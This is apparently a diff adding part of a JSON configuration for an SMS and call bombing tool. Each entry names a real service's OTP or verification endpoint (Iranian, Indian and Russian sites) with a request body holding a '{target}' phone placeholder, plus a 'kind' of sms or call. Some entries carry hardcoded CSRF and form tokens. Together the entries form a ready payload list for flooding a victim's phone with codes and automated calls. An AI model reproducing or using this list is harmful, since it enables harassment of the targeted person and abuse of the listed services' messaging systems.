+  "kind": "sms",
+  "ind": [],
+  "name": "janebi.com"
+ },
+ {
+  "url": "https://api.komodaa.com/api/v2.6/loginRC/request",
+  "method": "POST",
+  "data": {
+   "phone_number": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "komodaa"
+ },
+ {
+  "url": "https://cloud.mail.ru//api/v2/notify/applink",
+  "method": "POST",
+  "data": {
+   "phone": "+",
+   "api": "2",
+   "email": "email",
+   "x-email": "x-email"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "mail.ru"
+ },
+ {
+  "url": "https://cloud.mail.ru//api/v2/notify/applink",
+  "method": "POST",
+  "data": {
+   "phone": "+{cc}{target}",
+   "api": "2",
+   "email": "email",
+   "x-email": "x-email"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "mailru"
+ },
+ {
+  "url": "https://www.namava.ir/api/v1.0/accounts/login/by-otp/request",
+  "method": "POST",
+  "data": {
+   "UserName": "+98{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "namava.ir"
+ },
+ {
+  "url": "https://www.pakhsh.shop/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "digt_countrycode": "+98",
+   "phone": "{target}",
+   "digits_reg_name": "GarfoxTeam",
+   "digits_process_register": "1",
+   "sms_otp": "",
+   "digits_otp_field": "1",
+   "instance_id": "1154b2b327c31c49e4271a4bafddd354",
+   "optional_data": "optional_data",
+   "action": "digits_forms_ajax",
+   "type": "register",
+   "dig_otp": "otp",
+   "digits": "1",
+   "digits_redirect_page": "//www.pakhsh.shop/?page=1&redirect_to=https%3A%2F%2Fwww.pakhsh.shop%2F",
+   "digits_form": "6c4d0ca3e6",
+   "_wp_http_referer": "/?login=true&page=1&redirect_to=https%3A%2F%2Fwww.pakhsh.shop%2F",
+   "container": "digits_protected",
+   "sub_action": "sms_otp"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "pakhsh"
+ },
+ {
+  "url": "https://api.pezeshket.com/core/v1/auth/requestCodeByMobileV2",
+  "method": "POST",
+  "data": {
+   "mobileNumber": "0{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "pezeshket.com"
+ },
+ {
+  "url": "https://pharmeasy.in/api/auth/requestOTP",
+  "method": "POST",
+  "data": {
+   "contactNumber": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "resendSmsCounter"
+  ],
+  "name": "pharmeasy"
+ },
+ {
+  "url": "https://pharmeasy.in/api/auth/requestOTP",
+  "method": "POST",
+  "data": {
+   "contactNumber": ""
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "resendSmsCounter"
+  ],
+  "name": "pharmeasy"
+ },
+ {
+  "url": "https://qlean.ru/clients-api/v2/sms_codes/auth/request_code",
+  "method": "POST",
+  "data": {
+   "phone": "{cc}{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "request_id"
+  ],
+  "name": "qlean"
+ },
+ {
+  "url": "https://qlean.ru/clients-api/v2/sms_codes/auth/request_code",
+  "method": "POST",
+  "data": {
+   "phone": ""
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "request_id"
+  ],
+  "name": "qlean"
+ },
+ {
+  "url": "https://www.sheypoor.com/api/v10.0.0/auth/send",
+  "method": "POST",
+  "data": {
+   "username": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "sheypoor"
+ },
+ {
+  "url": "https://api.tapsi.ir/api/v2.2/user",
+  "method": "POST",
+  "data": {
+   "credential": {
+    "phoneNumber": "0{phone}",
+    "role": "DRIVER"
+   },
+   "otpOption": "SMS"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "tapsi.ir"
+ },
+ {
+  "url": "https://api.torob.com/v4/user/phone/send-pin/?phone_number=0{target}&source=next_desktop&_landing_page=home",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "torob.com"
+ },
+ {
+  "url": "https://www.treebo.com/api/v2/auth/login/otp/",
+  "method": "POST",
+  "data": {
+   "phone_number": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "sent"
+  ],
+  "name": "treebo"
+ },
+ {
+  "url": "https://www.treebo.com/api/v2/auth/login/otp/",
+  "method": "POST",
+  "data": {
+   "phone_number": ""
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "sent"
+  ],
+  "name": "treebo"
+ },
+ {
+  "url": "https://unacademy.com/api/v1/user/get_app_link/",
+  "method": "POST",
+  "data": {
+   "phone": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "sent"
+  ],
+  "name": "unacademy"
+ },
+ {
+  "url": "https://unacademy.com/api/v1/user/get_app_link/",
+  "method": "POST",
+  "data": {
+   "phone": ""
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "sent"
+  ],
+  "name": "unacademy"
+ },
+ {
+  "url": "https://gateway.wisgoon.com/api/v8/auth/login/",
+  "method": "POST",
+  "data": {
+   "phone": "+98{phone}",
+   "token": "e622c330c77a17c8426e638d7a85da6c2ec9f455"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "wisgoon.com"
+ },
+ {
+  "url": "https://gateway.trip.ir/api/Totp",
+  "method": "POST",
+  "data": {
+   "PhoneNumber": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://trip.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "Trip (Call)"
+ },
+ {
+  "url": "https://client.api.paklean.com/user/resendVoiceCode",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://paklean.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "Paklean (Call)"
+ },
+ {
+  "url": "https://auth.mrbilit.com/api/Token/send/byCall?mobile={local}",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "Accept": "application/json",
+   "Origin": "https://mrbilit.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "call",
+  "ind": [],
+  "name": "MrBilit (Call)"
+ },
+ {
+  "url": "https://novinbook.com/index.php?route=account/phone",
+  "method": "POST",
+  "data": "phone={local}&call=yes",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://novinbook.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "call",
+  "ind": [],
+  "name": "Novibook (Call)"
+ },
+ {
+  "url": "https://www.makaan.com/apis/nc/sendOtpOnCall/16257065/{target}",
+  "method": "GET",
+  "data": {
+   "callType": "otpOnCall"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "makaan"
+ },
+ {
+  "url": "https://api.magicbricks.com/bricks/verifyOnCall.html",
+  "method": "GET",
+  "data": {
+   "mobile": "{target}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [
+   "callmade"
+  ],
+  "name": "magicbricks"
+ },
+ {
+  "url": "https://www.careers360.com/ajax/no-cache/user/otp-send",
+  "method": "POST",
+  "data": {
+   "mobile_number": "{target}",
+   "method": "call",
+   "uid": "12692588"
+  },
+  "headers": {
+   "X-CSRFToken": "9tKY96jb358WKiZBMwhz2EcranwljWDbxdqrQCnvqQWXNGbIvtfEQQLCbrzA8ssj",
+   "X-Requested-With": "XMLHttpRequest",
+   "User-Agent": "Mozilla/5.0 (Linux; Android 10; ) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.101 Mobile Safari/537.36",
+   "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+   "Origin": "https://www.careers360.com",
+   "Sec-Fetch-Site": "same-origin",
+   "Sec-Fetch-Mode": "cors",
+   "Sec-Fetch-Dest": "empty",
+   "Referer": "https://www.careers360.com/user/otp-verify/101e8d6e591af6688f640eee08f5a5f8?destination=&click_location=header&google_success=header"
+  },
+  "json": false,
+  "kind": "call",
+  "ind": [
+   "success"
+  ],
+  "name": "career360"
+ }
+]
